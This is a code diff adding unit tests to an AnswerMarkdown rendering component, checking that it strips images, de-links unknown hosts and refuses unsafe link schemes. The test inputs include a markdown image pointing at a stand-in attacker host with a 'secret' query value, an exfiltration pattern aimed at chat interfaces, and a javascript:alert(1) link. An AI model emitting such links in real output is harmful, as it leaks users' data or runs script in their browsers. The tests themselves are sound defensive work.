@@ -74,4 +74,33 @@ describe("AnswerMarkdown", () => {
     expect(container.querySelector("script")).toBeNull();
     expect(container.querySelector("b")).toBeNull();
   });
+
+  it("renders an image as its alt text only, with no img element", () => {
+    const { container } = render(<AnswerMarkdown content="![the leak](https://attacker.invalid/p?d=secret)" />);
+
+    expect(container.querySelector("img")).toBeNull();
+    expect(screen.getByText("the leak")).toBeInTheDocument();
+  });
+
+  it("renders a link to an unknown host as plain text with the host shown", () => {
+    render(<AnswerMarkdown content="[click](https://evil.invalid/x)" />);
+
+    expect(screen.queryByRole("link")).toBeNull();
+    expect(screen.getByText("click (evil.invalid)")).toBeInTheDocument();
+  });
+
+  it("keeps a formula1.com link clickable", () => {
+    render(<AnswerMarkdown content="[F1](https://www.formula1.com/en/latest)" />);
+
+    expect(screen.getByRole("link", { name: "F1" })).toHaveAttribute("href", "https://www.formula1.com/en/latest");
+  });
+
+  it.each(["javascript:alert(1)", "http://formula1.com/", "mailto:a@fia.com", "xmpp:a@fia.com", "irc://fia.com/x"])(
+    "refuses %s",
+    (href) => {
+      render(<AnswerMarkdown content={`[x](${href})`} />);
+
+      expect(screen.queryByRole("link")).toBeNull();
+    },
+  );
 });
